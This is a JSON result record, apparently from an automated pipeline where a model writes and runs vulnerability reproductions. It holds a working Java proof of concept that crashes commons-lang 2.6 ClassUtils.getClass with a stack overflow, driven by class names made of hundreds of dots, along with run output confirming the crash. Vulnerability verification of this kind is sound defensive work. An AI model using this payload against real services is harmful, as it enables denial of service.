@@ -1,0 +1,57 @@
+{
+ "eid": "jeecg-commons-lang-2.6",
+ "component": "commons-lang:commons-lang",
+ "version": "2.6",
+ "fixed": "none on the 2.x line; the fix exists only in commons-lang3 3.18.0",
+ "verdict": "triggered",
+ "attempts": [
+  {
+   "eid": "jeecg-commons-lang-2.6",
+   "attempt": 1,
+   "usage": {
+    "completion_tokens": 26501,
+    "completion_tokens_details": {
+     "reasoning_tokens": 24149,
+     "text_tokens": 2351
+    },
+    "prompt_tokens": 1466,
+    "prompt_tokens_details": {
+     "cached_tokens": 512,
+     "image_tokens": 0,
+     "text_tokens": 1466
+    },
+    "total_tokens": 27967
+   },
+   "finish_reason": "stop",
+   "elapsed": 144.6,
+   "plan": {
+    "surface": "org.apache.commons.lang.ClassUtils#getClass(String) invoked with an attacker-controlled class name string (commons-lang 2.6)",
+    "files": [
+     {
+      "path": "ClassUtilsGetClassRepro.java",
+      "content": "import java.security.CodeSource;\nimport java.util.regex.Matcher;\nimport java.util.regex.Pattern;\n\nimport org.apache.commons.lang.ClassUtils;\n\n/**\n * Exercises org.apache.commons.lang.ClassUtils#getClass(String) with an\n * attacker controlled class name. commons-lang 2.x retries a failed lookup by\n * replacing the last '.' with '$' and recursing into\n * ClassUtils.getClass(ClassLoader, String, boolean), so recursion depth is\n * linear in the number of '.' characters in the supplied name.\n */\npublic class ClassUtilsGetClassRepro {\n\n    private static final int[] DOTS = {250, 500, 1000, 2000};\n    private static final int STACK_BYTES = 128 * 1024;\n    private static final int FALLBACK_STACK_BYTES = 512 * 1024;\n    private static final long PROBE_TIMEOUT_MS = 60000L;\n\n    private static final class Outcome {\n        volatile String kind = \"NOT_RUN\";\n        volatile int cuFrames = -1;\n        volatile String top = \"<none>\";\n        volatile long ms = -1L;\n    }\n\n    private static Outcome probe(final int dots, final int stackBytes) {\n        final Outcome o = new Outcome();\n        StringBuilder sb = new StringBuilder(dots * 2 + 1);\n        sb.append('a');\n        for (int i = 0; i < dots; i++) {\n            sb.append(\".a\");\n        }\n        final String className = sb.toString();\n\n        Runnable task = new Runnable() {\n            @Override\n            public void run() {\n                long t0 = System.nanoTime();\n                try {\n                    Class<?> c = ClassUtils.getClass(className);\n                    o.kind = \"RETURNED:\" + (c == null ? \"null\" : c.getName());\n                } catch (StackOverflowError soe) {\n                    o.kind = \"STACK_OVERFLOW\";\n                    try {\n                        StackTraceElement[] st = soe.getStackTrace();\n                        int n = 0;\n                        for (StackTraceElement e : st) {\n                            if (\"org.apache.commons.lang.ClassUtils\".equals(e.getClassName())\n                                    && \"getClass\".equals(e.getMethodName())) {\n                                n++;\n                            }\n                        }\n                        o.cuFrames = n;\n                        if (st.length > 0) {\n                            o.top = st[0].toString();\n                        }\n                    } catch (Throwable ignored) {\n                        o.top = \"<trace-unavailable>\";\n                    }\n                } catch (ClassNotFoundException cnfe) {\n                    o.kind = \"CLASS_NOT_FOUND\";\n                } catch (OutOfMemoryError oom) {\n                    o.kind = \"OUT_OF_MEMORY\";\n                } catch (Throwable t) {\n                    o.kind = \"OTHER:\" + t.getClass().getName();\n                } finally {\n                    o.ms = (System.nanoTime() - t0) / 1000000L;\n                }\n            }\n        };\n\n        Thread t = new Thread(null, task, \"cu-probe-\" + dots, stackBytes);\n        t.setDaemon(true);\n        boolean finished = false;\n        try {\n            t.start();\n        } catch (Throwable st) {\n            o.kind = \"START_FAILED:\" + st.getClass().getName();\n            return o;\n        }\n        try {\n            t.join(PROBE_TIMEOUT_MS);\n            finished = !t.isAlive();\n        } catch (InterruptedException ie) {\n            Thread.currentThread().interrupt();\n        }\n        if (!finished) {\n            o.kind = \"TIMEOUT\";\n        }\n        return o;\n    }\n\n    private static String libVersion() {\n        String v = null;\n        try {\n            Package p = ClassUtils.class.getPackage();\n            if (p != null) {\n                v = p.getImplementationVersion();\n            }\n        } catch (Throwable ignored) {\n        }\n        if (v != null && v.trim().length() > 0) {\n            return v.trim();\n        }\n        try {\n            CodeSource cs = ClassUtils.class.getProtectionDomain().getCodeSource();\n            if (cs != null && cs.getLocation() != null) {\n                Matcher m = Pattern.compile(\"commons-lang-(\\\\d+(?:\\\\.\\\\d+)*)\\\\.jar\")\n                        .matcher(cs.getLocation().getPath());\n                if (m.find()) {\n                    return m.group(1);\n                }\n            }\n        } catch (Throwable ignored) {\n        }\n        return \"unknown\";\n    }\n\n    public static void main(String[] args) {\n        System.out.println(\"LIBNAME=commons-lang:commons-lang\");\n        System.out.println(\"LIBVERSION=\" + libVersion());\n        System.out.println(\"API=org.apache.commons.lang.ClassUtils#getClass(String)\");\n        System.out.println(\"JAVA=\" + System.getProperty(\"java.version\"));\n        System.out.println(\"MAXHEAP_BYTES=\" + Runtime.getRuntime().maxMemory());\n\n        try {\n            Class<?> c = ClassUtils.getClass(\"java.lang.String\");\n            System.out.println(\"CONTROL_RESOLVE=\" + (c == String.class ? \"java.lang.String(OK)\" : String.valueOf(c)));\n        } catch (Throwable t) {\n            System.out.println(\"CONTROL_RESOLVE=FAILED:\" + t.getClass().getName());\n        }\n\n        int stackBytes = STACK_BYTES;\n        String verdict = null;\n        for (int i = 0; i < DOTS.length; i++) {\n            int dots = DOTS[i];\n            Outcome o = probe(dots, stackBytes);\n            if (o.kind.startsWith(\"START_FAILED\") && stackBytes < FALLBACK_STACK_BYTES) {\n                System.out.println(\"THREAD_START_RETRY=\" + o.kind + \" with_stack_bytes=\" + FALLBACK_STACK_BYTES);\n                stackBytes = FALLBACK_STACK_BYTES;\n                o = probe(dots, stackBytes);\n            }\n            System.out.println(\"ATTEMPT=\" + (i + 1)\n                    + \" dots=\" + dots\n                    + \" input_chars=\" + (dots * 2 + 1)\n                    + \" thread_stack_bytes=\" + stackBytes\n                    + \" outcome=\" + o.kind\n                    + \" classutils_getclass_frames=\" + o.cuFrames\n                    + \" top_frame=\" + o.top.replace('\\n', ' ')\n                    + \" elapsed_ms=\" + o.ms);\n            if (\"STACK_OVERFLOW\".equals(o.kind)) {\n                verdict = \"STACK_EXHAUSTED\";\n                break;\n            }\n            if (\"OUT_OF_MEMORY\".equals(o.kind)) {\n                verdict = \"HEAP_EXHAUSTED\";\n                break;\n            }\n            if (\"TIMEOUT\".equals(o.kind)) {\n                verdict = \"RESOURCE_EXHAUSTED\";\n                break;\n            }\n        }\n        if (verdict == null) {\n            verdict = \"NO_FAULT\";\n        }\n        System.out.println(\"ATTACKER_CONTROLLED=class name string handed to ClassUtils.getClass\");\n        System.out.println(\"RESULT=\" + verdict);\n        System.out.flush();\n    }\n}\n"
+     }
+    ],
+    "run": {
+     "kind": "java",
+     "main_class": "ClassUtilsGetClassRepro"
+    },
+    "expect": {
+     "fault_token": "STACK_EXHAUSTED",
+     "why": "In commons-lang 2.6, ClassUtils.getClass(ClassLoader,String,boolean) catches ClassNotFoundException, replaces the last '.' with '$' and calls itself recursively on the rewritten name. Each recursion level consumes one '.' of the attacker-supplied name, so an input such as \"a.a.a...a\" (thousands of dots) drives recursion depth linear in the input length. The stack is exhausted long before the recursion terminates and the caller of ClassUtils.getClass receives a StackOverflowError (an Error that applications rarely catch), which is exactly the uncontrolled-recursion defect fixed only in commons-lang3 3.18.0."
+    },
+    "rationale": "The advisory surface is a ClassUtils.getClass(...) call site fed an attacker-controlled class name, so the reproduction calls the public org.apache.commons.lang.ClassUtils.getClass(String) from commons-lang 2.6 with a generated name of the form 'a' + '.a' * N. A short control ('java.lang.String') first proves the entry point works; then the program probes increasing N in its own thread with a deliberately modest stack (128 KB, 4-8x below the JVM default) so that a few thousand characters already exceed the recursion budget while heap stays small (the 2.6 code keeps the previous name and the ClassNotFoundException of each level alive across the recursive call, so memory grows with depth^2 and must be kept bounded). The Python-free single-file program prints LIBVERSION taken at run time from ClassUtils.class.getPackage().getImplementationVersion() (falling back to parsing the usual-commons-lang code source jar name, never a hard-coded constant), reports the outcome of every attempt and how many ClassUtils.getClass frames appear in the recorded StackOverflowError trace, and emits RESULT=STACK_EXHAUSTED only if a StackOverflowError was actually observed while the library recursed. If all attempts merely return ClassNotFoundException, the program honestly prints RESULT=NO_FAULT; if heap or time runs out first it reports HEAP_EXHAUSTED / RESOURCE_EXHAUSTED accordingly."
+   },
+   "rc": 0,
+   "elapsed_run": 0.69,
+   "stdout": "LIBNAME=commons-lang:commons-lang\r\nLIBVERSION=2.6\r\nAPI=org.apache.commons.lang.ClassUtils#getClass(String)\r\nJAVA=17.0.18\r\nMAXHEAP_BYTES=268435456\r\nCONTROL_RESOLVE=java.lang.String(OK)\r\nATTEMPT=1 dots=250 input_chars=501 thread_stack_bytes=131072 outcome=CLASS_NOT_FOUND classutils_getclass_frames=-1 top_frame=<none> elapsed_ms=30\r\nATTEMPT=2 dots=500 input_chars=1001 thread_stack_bytes=131072 outcome=STACK_OVERFLOW classutils_getclass_frames=329 top_frame=java.base/sun.net.util.IPAddressUtil.checkHostString(IPAddressUtil.java:569) elapsed_ms=22\r\nATTACKER_CONTROLLED=class name string handed to ClassUtils.getClass\r\nRESULT=STACK_EXHAUSTED\r\n",
+   "stderr": "",
+   "grade": "fault",
+   "token": "STACK_EXHAUSTED",
+   "why": "the program reported an adverse effect"
+  }
+ ],
+ "token": "STACK_EXHAUSTED",
+ "attempt_used": 1,
+ "wall_s": 145.2
+}
